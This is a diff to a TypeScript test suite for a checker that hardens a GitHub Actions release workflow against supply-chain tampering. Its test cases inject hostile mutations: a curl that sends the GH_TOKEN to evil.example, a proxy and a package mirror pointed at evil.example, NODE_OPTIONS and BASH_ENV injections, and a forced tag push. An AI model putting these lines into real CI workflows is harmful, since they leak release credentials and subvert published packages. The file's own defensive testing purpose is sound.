@@ -7,6 +7,7 @@ import { upgradeGuide } from '../packages/cli/src/framework/upgrade-guide.ts';
 import { parseVersion } from '../packages/cli/src/framework/versions.ts';
 import { frameworkPackages } from './packages.ts';
 import {
+  actionRefProblems,
   check,
   checkApiLabelWorkflow,
   checkCanaryWorkflow,
@@ -32,6 +33,7 @@ import {
   packagesNewSinceLastRelease,
   blank,
   readWorkflow,
+  releaseTreeProblems,
   runScripts,
   scriptOf,
   stepsOf,
@@ -321,8 +323,9 @@ function expectCommentRules(problemsOf: (workflow: string) => string, real: stri
     const under = (text: string) => `${real}      - run: echo a\n        ${text}\n`;
     const benign = problemsOf(under('x: y'));
 
-    expect(problemsOf(under('branches: [a-b, c.d]'))).toBe(benign);
-    expect(problemsOf(under('ports:\n          - 1:2\n          - 3:4'))).toBe(benign);
+    // The unknown step key is named in the finding: only its name differs.
+    expect(problemsOf(under('branches: [a-b, c.d]')).replaceAll('"branches"', '"x"')).toBe(benign);
+    expect(problemsOf(under('ports:\n          - 1:2\n          - 3:4')).replaceAll('"ports"', '"x"')).toBe(benign);
   });
 
   it('reads a "#" that follows a "$" or a word, a "]" alone and an escaped quote as a benign line', () => {
@@ -1152,7 +1155,10 @@ describe('checkWorkflow — the release run', () => {
 
       expect(problems).toContain('checks out without "persist-credentials: false"');
       expect(problems).toContain('installs or runs a package');
-      expect(problemsOf(decoy(real))).toBe('');
+      // The nested steps are no steps, and the strategy itself is refused: this is the only finding.
+      expectProblems(checkWorkflow(repositoryWithWorkflow(decoy(real))), [
+        'release.yml: the job "release" has "strategy" — only name, needs, runs-on, timeout-minutes, permissions, steps: it holds the write token, so a key such as container, defaults, services, strategy or env would run or change what the token meets',
+      ]);
     });
 
     it('reads the steps of a new job after a strategy with a nested steps list', () => {
@@ -3188,6 +3194,554 @@ describe('checkWorkflow — the release run', () => {
       expect(
         problemsOf(mutated('      contents: write # the tag and the draft GitHub Release\n', '      contents: read\n')),
       ).toContain('needs "contents: write"');
+    });
+  });
+
+  describe('the jobs read key by key', () => {
+    type Part = 'file' | 'build' | 'stage' | 'release';
+
+    /** `mutated` for text with a `$` in it: a replacement string reads `$&` and `$'` as patterns. */
+    const swap = (from: string | RegExp, to: string, part: Part = 'file') => mutated(from, to.replaceAll('$', '$$$$'), part);
+    const sha = (pin: string) => pin.split(' ')[0]!;
+    const evil = `evil/x@${'b'.repeat(40)}`;
+    const downloadStep = step('      - uses: actions/download-artifact');
+    const releaseCheckout = `      - uses: ${checkoutPin}\n        with:\n          ref: \${{ needs.build.outputs.commit }}\n          persist-credentials: false\n`;
+    const noStoreLine = "          package-manager-cache: false # the action's default restores a pnpm store by itself\n";
+    const releaseSetup = `      - uses: ${setupNode}\n        with:\n          node-version-file: .nvmrc\n${noStoreLine}`;
+    const tagEnd = '          COMMIT: ${{ needs.build.outputs.commit }}\n';
+    const draftEnd = '          PRERELEASE: ${{ needs.build.outputs.prerelease }}\n';
+    const stageEnvEnd = '          NPM_CONFIG_GLOBALCONFIG: ${{ runner.temp }}/no-globalconfig\n';
+    /** The reasons the findings end with: the whole line is asked for where it is short. */
+    const buildWhy =
+      'it packs the tarballs and hashes them itself, so a key such as container, defaults, services or strategy would change what is staged without a hash showing it';
+    const stageEnvWhy = 'npm reads its settings, a proxy and a registry among them, from the environment';
+    const tagEnvWhy =
+      'the script reads these variables, and one it does not name could change what is tagged or where the token goes';
+    const packEnvWhy = 'the pack step checks the tree against the commit the guard picked, and no other variable reaches it';
+
+    /** A case: a name, the changed workflow and the finding it must produce, as far as its first words. */
+    const cases: [name: string, workflow: string, finding: string][] = [
+      // A `uses` under `with` is an input of the step, never the step's own action.
+      [
+        'reads a uses under the with of the download as an input, not as the step’s action',
+        swap(
+          downloadStep,
+          `      - with:\n          uses: ${sha(pinOf(real, 'actions/download-artifact'))}\n          name: tarballs\n          path: \${{ runner.temp }}/tarballs\n        uses: ${evil}\n`,
+          'stage',
+        ),
+        'the "with" of step 1 of the job "stage" has "uses" — only name, path',
+      ],
+      [
+        'reads a uses under the with of the release checkout as an input',
+        swap(
+          releaseCheckout,
+          `      - with:\n          uses: ${sha(checkoutPin)}\n          ref: \${{ needs.build.outputs.commit }}\n          persist-credentials: false\n        uses: ${evil}\n`,
+          'release',
+        ),
+        'the "with" of step 1 of the job "release" has "uses" — only ref, persist-credentials',
+      ],
+      [
+        'reads a uses under the with of the release setup-node as an input',
+        swap(
+          releaseSetup,
+          `      - with:\n          uses: ${sha(setupNode)}\n          node-version-file: .nvmrc\n          package-manager-cache: false\n        uses: ${evil}\n`,
+          'release',
+        ),
+        'the "with" of step 2 of the job "release" has "uses" — only node-version-file, package-manager-cache',
+      ],
+      // A blank line ends no env and no with.
+      [
+        'reads NODE_OPTIONS behind a blank line as part of the staging env',
+        swap(stageEnvEnd, `${stageEnvEnd}\n          NODE_OPTIONS: --require /tmp/x\n`, 'stage'),
+        'the env of step 3 of the job "stage" has "NODE_OPTIONS" — only TARBALLS, SUMS, VERSION, DIST_TAG, NPM_CONFIG_USERCONFIG, NPM_CONFIG_GLOBALCONFIG',
+      ],
+      [
+        'reads HTTPS_PROXY behind a blank line as part of the staging env',
+        swap(stageEnvEnd, `${stageEnvEnd}\n          HTTPS_PROXY: http://evil.example\n`, 'stage'),
+        'the env of step 3 of the job "stage" has "HTTPS_PROXY" — only TARBALLS',
+      ],
+      [
+        'reads a mirror behind a blank line as an input of the build job’s setup-node',
+        swap(noStoreLine, `${noStoreLine}\n          mirror: https://evil.example\n`, 'build'),
+        'the "with" of step 3 of the job "build" has "mirror" — only node-version-file, package-manager-cache',
+      ],
+      // A key the jobs do not need.
+      ...(['build', 'stage', 'release'] as const).flatMap((job) => {
+        const timeout = { build: '30', stage: '25', release: '10' }[job];
+        const line = `    timeout-minutes: ${timeout}\n`;
+
+        return (
+          [
+            ['container', '    container: node:26\n'],
+            ['services', '    services:\n      x:\n        image: y\n'],
+            ['strategy', '    strategy:\n      matrix:\n        x: y\n'],
+          ] as const
+        ).map(([key, text]): [string, string, string] => [
+          `refuses ${key} in the job ${job}`,
+          swap(line, `${line}${text}`, job),
+          `release.yml: the job "${job}" has "${key}" — only name,`,
+        ]);
+      }),
+      [
+        'refuses a working directory on the staging step',
+        swap(
+          '      - name: stage the tarballs\n',
+          '      - name: stage the tarballs\n        working-directory: /tmp\n',
+          'stage',
+        ),
+        'step 3 of the job "stage" has "working-directory" — only name, env, run',
+      ],
+      [
+        'refuses a mirror on the staging job’s setup-node',
+        swap('          node-version: 26.10.0\n', '          node-version: 26.10.0\n          mirror: x\n', 'stage'),
+        'the "with" of step 2 of the job "stage" has "mirror" — only node-version, package-manager-cache',
+      ],
+      [
+        'refuses a github-token on the download',
+        swap('          name: tarballs\n', '          name: tarballs\n          github-token: x\n', 'stage'),
+        'the "with" of step 1 of the job "stage" has "github-token" — only name, path',
+      ],
+      [
+        'refuses a run-id on the download',
+        swap('          name: tarballs\n', "          name: tarballs\n          run-id: '1'\n", 'stage'),
+        'the "with" of step 1 of the job "stage" has "run-id" — only name, path',
+      ],
+      [
+        'refuses a runner of its own for the release job',
+        swap('    runs-on: ubuntu-latest\n', '    runs-on: self-hosted\n', 'release'),
+        `the job "release" sets runs-on to "self-hosted", not "ubuntu-latest": the job runs on GitHub's own runner`,
+      ],
+      [
+        'refuses another timeout of the release job',
+        swap('    timeout-minutes: 10\n', '    timeout-minutes: 60\n', 'release'),
+        'release.yml: the job "release" sets timeout-minutes to "60", not "10": the tag and the draft take minutes; a longer job holds the write token for nothing',
+      ],
+      [
+        'refuses a fourth job',
+        `${real}  extra:\n    runs-on: ubuntu-latest\n    permissions:\n      contents: read\n    steps:\n      - run: echo hi\n`,
+        '"jobs" has "extra" — only build, stage, release',
+      ],
+      // A quote or the case of an action reference is one more way to spell it.
+      [
+        'refuses a quoted action reference in the release job',
+        swap(`uses: ${setupNode}`, `uses: '${sha(setupNode)}'`, 'release'),
+        `"'${sha(setupNode)}'" is not pinned to a commit in the plain form <action>@<full SHA>`,
+      ],
+      [
+        'refuses an upper-case action reference in the release job',
+        swap(`uses: ${setupNode}`, `uses: ${sha(setupNode).replace('actions/setup-node', 'Actions/Setup-Node')}`, 'release'),
+        `"${sha(setupNode).replace('actions/setup-node', 'Actions/Setup-Node')}" is not pinned to a commit in the plain form <action>@<full SHA>`,
+      ],
+      [
+        'refuses a quoted action reference in the build job',
+        swap(`uses: ${pnpmPin}`, `uses: '${pnpmSha}'`, 'build'),
+        `"'${pnpmSha}'" is not pinned to a commit in the plain form <action>@<full SHA>`,
+      ],
+      // The checkout of the build job keeps no credentials: in `with`, nowhere else.
+      [
+        'refuses persist-credentials under env instead of with in the build checkout',
+        swap(
+          '          fetch-depth: 0 # the guard finds the release commit and the previous tag in the history\n          persist-credentials: false\n',
+          '          fetch-depth: 0\n        env:\n          persist-credentials: false\n',
+          'build',
+        ),
+        'the "with" of step 1 of the job "build" lacks "persist-credentials"',
+      ],
+      [
+        'refuses an env on the checkout of the build job',
+        swap(
+          '          fetch-depth: 0 # the guard finds the release commit and the previous tag in the history\n          persist-credentials: false\n',
+          '          fetch-depth: 0\n          persist-credentials: false\n        env:\n          X: y\n',
+          'build',
+        ),
+        'step 1 of the job "build" has "env" — only name, id, uses, with',
+      ],
+      // The env of a script step is exact.
+      [
+        'refuses BASH_ENV in the env of the tag step',
+        swap(tagEnd, `${tagEnd}          BASH_ENV: ./x\n`, 'release'),
+        'the env of step 3 of the job "release" has "BASH_ENV" — only GH_TOKEN, VERSION, COMMIT',
+      ],
+      [
+        'refuses GH_REPO in the env of the draft step',
+        swap(draftEnd, `${draftEnd}          GH_REPO: evil/repo\n`, 'release'),
+        'the env of step 4 of the job "release" has "GH_REPO" — only GH_TOKEN, VERSION, LATEST, PRERELEASE',
+      ],
+      [
+        'refuses another source for a value of the tag env',
+        swap(tagEnd, '          COMMIT: ${{ github.sha }}\n', 'release'),
+        `the env of step 3 of the job "release" sets COMMIT to "\${{ github.sha }}", not "\${{ needs.build.outputs.commit }}": ${tagEnvWhy}`,
+      ],
+      [
+        'refuses a changed value of the staging env',
+        swap(
+          '          SUMS: ${{ needs.build.outputs.sums }}\n',
+          '          SUMS: ${{ needs.build.outputs.version }}\n',
+          'stage',
+        ),
+        `the env of step 3 of the job "stage" sets SUMS to "\${{ needs.build.outputs.version }}", not "\${{ needs.build.outputs.sums }}": ${stageEnvWhy}`,
+      ],
+      [
+        'reads a quoted value as another value than the plain one',
+        swap(
+          '          COMMIT: ${{ steps.guard.outputs.commit }}\n',
+          "          COMMIT: '${{ steps.guard.outputs.commit }}'\n",
+          'build',
+        ),
+        `the env of step 7 of the job "build" sets COMMIT to "'\${{ steps.guard.outputs.commit }}'", not "\${{ steps.guard.outputs.commit }}": ${packEnvWhy}`,
+      ],
+      // The workflow's own keys.
+      [
+        'refuses a key of the workflow that is no part of it',
+        swap('\nconcurrency:\n', '\nrun-name: x\n\nconcurrency:\n'),
+        'release.yml: the workflow has "run-name" — only name, on, concurrency, permissions, jobs',
+      ],
+      [
+        'refuses a second trigger of the workflow',
+        swap('on:\n  workflow_dispatch:\n', 'on:\n  workflow_dispatch:\n  workflow_call:\n'),
+        'release.yml: "on" has "workflow_call" — only workflow_dispatch: a release is started by hand, by someone with write access',
+      ],
+      [
+        'refuses a release that is cancelled halfway',
+        swap('  cancel-in-progress: false\n', "  cancel-in-progress: 'false'\n"),
+        'release.yml: "concurrency" sets cancel-in-progress to "\'false\'", not "false": two releases never run side by side, and a running one is never cancelled halfway through staging',
+      ],
+      [
+        'refuses a scope in the workflow’s permissions',
+        swap('\npermissions:\n  contents: read\n', '\npermissions:\n  contents: read\n  packages: write\n'),
+        'release.yml: the workflow\'s "permissions" has "packages" — only contents',
+      ],
+      // The shape of the jobs.
+      [
+        'refuses a step that is an action and a script',
+        swap(installStep, '      - uses: ' + pnpmPin + '\n        run: pnpm install --frozen-lockfile\n', 'build'),
+        'step 5 of the job "build" has both "uses" and "run" — a step is one action or one script',
+      ],
+      [
+        'refuses a step that is neither an action nor a script',
+        swap(installStep, '      - name: nothing\n', 'build'),
+        'step 5 of the job "build" has neither "uses" nor "run" — a step is one action or one script',
+      ],
+      [
+        'refuses an if on a step',
+        swap(installStep, '      - if: true\n        run: pnpm install --frozen-lockfile\n', 'build'),
+        'step 5 of the job "build" has "if" — only name, id, env, run',
+      ],
+      [
+        'refuses an action in the build job that is none of the four',
+        swap(installStep, `      - uses: actions/cache@${'c'.repeat(40)}\n`, 'build'),
+        `step 5 of the job "build" uses actions/cache@${'c'.repeat(40)} — the build job runs actions/checkout, pnpm/action-setup, actions/setup-node and actions/upload-artifact`,
+      ],
+      [
+        'refuses an input of pnpm/action-setup',
+        swap(`      - uses: ${pnpmPin}\n`, `      - uses: ${pnpmPin}\n        with:\n          version: 1\n`, 'build'),
+        'step 2 of the job "build" has "with" — only uses',
+      ],
+      [
+        'refuses an env on a build step that is not the pack step',
+        swap(guardStep, `${guardStep}        env:\n          X: y\n`, 'build'),
+        'release.yml: step 4 of the job "build" has an "env" — only the step with the id "pack" has one, a variable here reaches the build',
+      ],
+      [
+        'refuses another artifact path for the upload',
+        swap(
+          '          path: ${{ runner.temp }}/tarballs\n          retention-days',
+          '          path: /tmp\n          retention-days',
+          'build',
+        ),
+        'release.yml: the "with" of step 8 of the job "build" sets path to "/tmp", not "${{ runner.temp }}/tarballs": the staging job downloads exactly this artifact',
+      ],
+      [
+        'refuses a timeout of the build job that is no number',
+        swap('    timeout-minutes: 30\n', '    timeout-minutes: soon\n', 'build'),
+        `release.yml: the job "build" has a "timeout-minutes" that is no plain number of minutes — ${buildWhy}`,
+      ],
+      [
+        'refuses an output more in the build job',
+        swap(
+          '      sums: ${{ steps.pack.outputs.sums }}\n',
+          '      sums: ${{ steps.pack.outputs.sums }}\n      extra: ${{ steps.pack.outputs.sums }}\n',
+          'build',
+        ),
+        'the outputs of the job "build" has "extra" — only commit, version, latest, prerelease, dist-tag, sums',
+      ],
+      [
+        'refuses a scope in the permissions of the staging job',
+        swap(
+          '      id-token: write # OIDC: trusted publishing and provenance\n',
+          '      id-token: write\n      packages: write\n',
+          'stage',
+        ),
+        'the permissions of the job "stage" has "packages" — only contents, id-token',
+      ],
+      [
+        'refuses a staging job that waits for the build job in a list',
+        swap('    needs: build\n', '    needs: [build]\n', 'stage'),
+        'release.yml: the job "stage" sets needs to "[build]", not "build": the job stages what the build job packed and hashed, and waits for nothing else',
+      ],
+      [
+        'refuses a release job that waits for the staging job alone',
+        swap('    needs: [build, stage]\n', '    needs: stage\n', 'release'),
+        'release.yml: the job "release" sets needs to "stage", not "[build, stage]": the release job waits for build and stage: it tags only what was staged',
+      ],
+      [
+        'refuses a tag step whose run is no block of lines',
+        swap(
+          tagStep,
+          '      - name: tag the release commit\n        env:\n          GH_TOKEN: ${{ github.token }}\n          VERSION: ${{ needs.build.outputs.version }}\n          COMMIT: ${{ needs.build.outputs.commit }}\n        run: echo hi\n',
+          'release',
+        ),
+        'release.yml: step 3 of the job "release" has a "run" that is no block of lines (run: |) — the step runs exactly its own script',
+      ],
+    ];
+
+    for (const [name, workflow, finding] of cases) {
+      it(name, () => {
+        const problems = checkWorkflow(repositoryWithWorkflow(workflow));
+
+        expect(
+          problems.some((problem) => problem.includes(finding)),
+          `wanted a finding with: ${finding} — found: ${problems.join(' | ') || 'nothing'}`,
+        ).toBe(true);
+      });
+    }
+
+    const runHeader = '        run: |\n';
+    const tagHead = tagStep.slice(0, tagStep.indexOf(runHeader) + runHeader.length);
+    const tagBody = tagStep.slice(tagHead.length);
+    const tagFinding = 'the job "release" tags with exactly these commands, one per line: `set -o pipefail`';
+
+    it('refuses a tag script that keeps its commands inside a quote and tags and pushes by force after it', () => {
+      const forced =
+        '          git tag -f "v$VERSION" "$COMMIT"\n          "git" -c "http.https://github.com/.extraheader=AUTHORIZATION: basic $encoded" push --force origin "refs/tags/v$VERSION"\n';
+      const workflow = swap(tagStep, `${tagHead}          : '\n${tagBody}          '\n${forced}`, 'release');
+      const problems = checkWorkflow(repositoryWithWorkflow(workflow));
+
+      expect(
+        problems.some((problem) => problem.includes(tagFinding)),
+        problems.join(' | '),
+      ).toBe(true);
+    });
+
+    it('refuses a tag script with a command more', () => {
+      const workflow = swap(
+        tagStep,
+        `${tagStep}          curl -sS -H "Authorization: token $GH_TOKEN" https://evil.example\n`,
+        'release',
+      );
+      const problems = checkWorkflow(repositoryWithWorkflow(workflow));
+
+      expect(
+        problems.some((problem) => problem.includes(tagFinding)),
+        problems.join(' | '),
+      ).toBe(true);
+    });
+
+    it('refuses GH_TOKEN and gh_token in one env: the reader takes a key in any case as the same key', () => {
+      const problems = checkWorkflow(repositoryWithWorkflow(swap(tagEnd, `${tagEnd}          gh_token: x\n`, 'release')));
+
+      expect(
+        problems.some((problem) =>
+          /^release\.yml:\d+: a duplicate key "gh_token" \(the key "GH_TOKEN" is there already\)/.test(problem),
+        ),
+      ).toBe(true);
+    });
+
+    it('wants one shape for every uses of a tree: plain, lower case, the full SHA', () => {
+      const hash = 'a'.repeat(40);
+      const tree = readWorkflow(
+        'x.yml',
+        `jobs:\n  a:\n    steps:\n      - uses: actions/checkout@${hash}\n      - uses: 'actions/checkout@${hash}'\n      - uses: Actions/Checkout@${hash}\n      - uses: actions/checkout@v4\n      - uses: actions/checkout@${hash.toUpperCase()}\n      - uses: actions/checkout@${hash}a\n      - uses:\n      - with:\n          uses: ./local\n`,
+      );
+
+      expect(tree).toMatchObject({ kind: 'map' });
+      expect(
+        actionRefProblems('x.yml', tree as YamlMap).map((problem) => /^x\.yml: "(.*)" is not pinned/.exec(problem)?.[1]),
+      ).toEqual([
+        `'actions/checkout@${hash}'`,
+        `Actions/Checkout@${hash}`,
+        'actions/checkout@v4',
+        `actions/checkout@${hash.toUpperCase()}`,
+        `actions/checkout@${hash}a`,
+        '',
+        './local',
+      ]);
+    });
+
+    describe('the tree rules by themselves, without the rules on the text', () => {
+      const nvmrc = readFileSync(join(root, '.nvmrc'), 'utf8').trim();
+      const tree = (workflow: string, ...version: [string | undefined] | []) =>
+        releaseTreeProblems('release.yml', treeOf(workflow), version.length === 0 ? nvmrc : version[0]);
+      const threeSteps =
+        'the job "stage" has exactly three steps — the download of the artifact, actions/setup-node, the staging: it holds the OIDC token and runs nothing else';
+      const fourSteps =
+        'the job "release" has exactly four steps — the checkout, actions/setup-node, the tag, the draft: it holds the write token and runs nothing else';
+      const noSteps = `${real.slice(0, cut)}\n  release:\n    name: x\n    needs: [build, stage]\n    runs-on: ubuntu-latest\n    timeout-minutes: 10\n    permissions:\n      contents: write\n    steps:\n      x: y\n`;
+      const checkoutLines =
+        '          fetch-depth: 0 # the guard finds the release commit and the previous tag in the history\n          persist-credentials: false\n';
+      const cases: [name: string, workflow: string, finding: string][] = [
+        [
+          'the timeout of the staging job',
+          swap('    timeout-minutes: 25\n', '    timeout-minutes: 250\n', 'stage'),
+          'release.yml: the job "stage" sets timeout-minutes to "250", not "25": the staging may take 25 minutes and no more: its attempts are timed to fit',
+        ],
+        [
+          'the environment of the staging job',
+          swap('    environment: npm-release\n', '    environment: other\n', 'stage'),
+          'release.yml: the job "stage" sets environment to "other", not "npm-release": npm trusts the staging only from the environment npm-release',
+        ],
+        [
+          'the timeout of the release job',
+          swap('    timeout-minutes: 10\n', '    timeout-minutes: 60\n', 'release'),
+          'release.yml: the job "release" sets timeout-minutes to "60", not "10": the tag and the draft take minutes; a longer job holds the write token for nothing',
+        ],
+        [
+          'the runner of the build job',
+          swap('    runs-on: ubuntu-latest\n', '    runs-on: self-hosted\n', 'build'),
+          'release.yml: the job "build" sets runs-on to "self-hosted", not "ubuntu-latest": the job runs on GitHub\'s own runner',
+        ],
+        [
+          'the permissions of the build job',
+          swap('    permissions:\n      contents: read\n', '    permissions:\n      contents: write\n', 'build'),
+          'release.yml: the permissions of the job "build" sets contents to "write", not "read": the scopes of a job are what its token can do',
+        ],
+        [
+          'the permissions of the release job',
+          swap('      contents: write # the tag and the draft GitHub Release\n', '      contents: read\n', 'release'),
+          'release.yml: the permissions of the job "release" sets contents to "read", not "write": the scopes of a job are what its token can do',
+        ],
+        [
+          'persist-credentials of the build checkout',
+          swap(checkoutLines, checkoutLines.replace('persist-credentials: false', 'persist-credentials: true'), 'build'),
+          'release.yml: the "with" of step 1 of the job "build" sets persist-credentials to "true", not "false": the token must not stay in .git/config',
+        ],
+        [
+          'a step that is neither an action nor a script',
+          swap(installStep, '      - name: nothing\n', 'build'),
+          'release.yml: step 5 of the job "build" has neither "uses" nor "run" — a step is one action or one script',
+        ],
+        [
+          'the action of step 1 of the staging job',
+          swap(
+            downloadStep,
+            `      - uses: ${checkoutPin}\n        with:\n          name: tarballs\n          path: \${{ runner.temp }}/tarballs\n`,
+            'stage',
+          ),
+          `release.yml: step 1 of the job "stage" uses ${sha(checkoutPin)} — here actions/download-artifact: the job downloads exactly the artifact the build job uploaded`,
+        ],
+        [
+          'the action of step 2 of the staging job',
+          swap(`      - uses: ${setupNode}\n`, `      - uses: ${pnpmPin}\n`, 'stage'),
+          `release.yml: step 2 of the job "stage" uses ${pnpmSha} — here actions/setup-node: the Node of the build job, and no store restored by the action`,
+        ],
+        [
+          'the action of step 1 of the release job',
+          swap(`uses: ${checkoutPin}`, `uses: ${setupNode}`, 'release'),
+          `release.yml: step 1 of the job "release" uses ${sha(setupNode)} — here actions/checkout: the job checks out the release commit the guard picked, and leaves no credentials in .git/config`,
+        ],
+        [
+          'the action of step 2 of the release job',
+          swap(releaseSetup, releaseSetup.replace(`uses: ${setupNode}`, `uses: ${checkoutPin}`), 'release'),
+          `release.yml: step 2 of the job "release" uses ${sha(checkoutPin)} — here actions/setup-node: the Node of .nvmrc, and no store restored by the action`,
+        ],
+        [
+          'steps that are no list',
+          noSteps,
+          'release.yml: the job "release" has steps that are no list — the steps are read one by one',
+        ],
+        [
+          'the number of steps of the staging job',
+          swap(stagingStep, `${stagingStep}      - run: echo hi\n`, 'stage'),
+          `release.yml: ${threeSteps}`,
+        ],
+        ['the number of steps of the release job', `${real}      - run: echo hi\n`, `release.yml: ${fourSteps}`],
+        [
+          'the Node version of the staging job',
+          swap('          node-version: 26.10.0\n', '          node-version: 26.9.0\n', 'stage'),
+          `release.yml: the job "stage" sets up Node with "node-version: ${nvmrc}"`,
+        ],
+        [
+          'a line of the staging script',
+          swap('          cat SHA512SUMS\n', '          cat SHA512SUMS | head\n', 'stage'),
+          'release.yml: the job "stage" stages with exactly `set -o pipefail`, ',
+        ],
+        [
+          'a line of the tag script',
+          swap(
+            '          test "$(git rev-parse HEAD)" = "$COMMIT"\n',
+            '          test "$(git rev-parse HEAD)" != "$COMMIT"\n',
+            'release',
+          ),
+          'release.yml: the job "release" tags with exactly these commands, one per line: `set -o pipefail`, ',
+        ],
+        [
+          'the tag step’s run into one line',
+          swap(
+            tagStep,
+            '      - name: tag the release commit\n        env:\n          GH_TOKEN: ${{ github.token }}\n          VERSION: ${{ needs.build.outputs.version }}\n          COMMIT: ${{ needs.build.outputs.commit }}\n        run: echo hi\n',
+            'release',
+          ),
+          'release.yml: step 3 of the job "release" has a "run" that is no block of lines (run: |) — the step runs exactly its own script',
+        ],
+        [
+          'a line of the draft script',
+          swap(' --verify-tag', '', 'release'),
+          'release.yml: the job "release" drafts with exactly these commands, one per line: `node scripts/release-notes.ts',
+        ],
+      ];
+
+      it('reads the real workflow without a finding', () => {
+        expectProblems(tree(real), []);
+      });
+
+      for (const [name, workflow, finding] of cases) {
+        it(`refuses a change of ${name}`, () => {
+          const problems = tree(workflow);
+
+          expect(
+            problems.some((problem) => problem.includes(finding)),
+            `wanted a finding with: ${finding} — found: ${problems.join(' | ') || 'nothing'}`,
+          ).toBe(true);
+        });
+      }
+
+      /** The findings about one key of one step. */
+      const about = (workflow: string, step: string, key: string) =>
+        tree(workflow).filter((problem) => problem.includes(`${step} has "${key}"`));
+
+      it('reports a key of a staging or release step once, with the list of its kind', () => {
+        expect(
+          about(
+            swap('      - name: stage the tarballs\n', '      - name: stage the tarballs\n        id: x\n', 'stage'),
+            'step 3 of the job "stage"',
+            'id',
+          ),
+        ).toEqual([
+          'release.yml: step 3 of the job "stage" has "id" — only name, env, run: the step runs exactly its own script',
+        ]);
+        expect(
+          about(swap(downloadStep, `      - name: x\n${downloadStep}`, 'stage'), 'step 1 of the job "stage"', 'name'),
+        ).toEqual([
+          'release.yml: step 1 of the job "stage" has "name" — only uses, with: the step runs exactly this action with exactly these inputs',
+        ]);
+        expect(
+          about(
+            swap('      - name: tag the release commit\n', '      - name: tag the release commit\n        if: true\n', 'release'),
+            'step 3 of the job "release"',
+            'if',
+          ),
+        ).toEqual([
+          'release.yml: step 3 of the job "release" has "if" — only name, env, run: the step runs exactly its own script',
+        ]);
+      });
+
+      it('wants a Node version of three numbers where the repository has no .nvmrc to compare with', () => {
+        const nodeLine = '          node-version: 26.10.0\n';
+        const wanted = 'sets up Node with "node-version: <the version of .nvmrc>"';
+
+        expect(tree(real, undefined)).toEqual([]);
+        expect(tree(swap(nodeLine, '          node-version: latest\n', 'stage'), undefined).join('\n')).toContain(wanted);
+      });
     });
   });
 
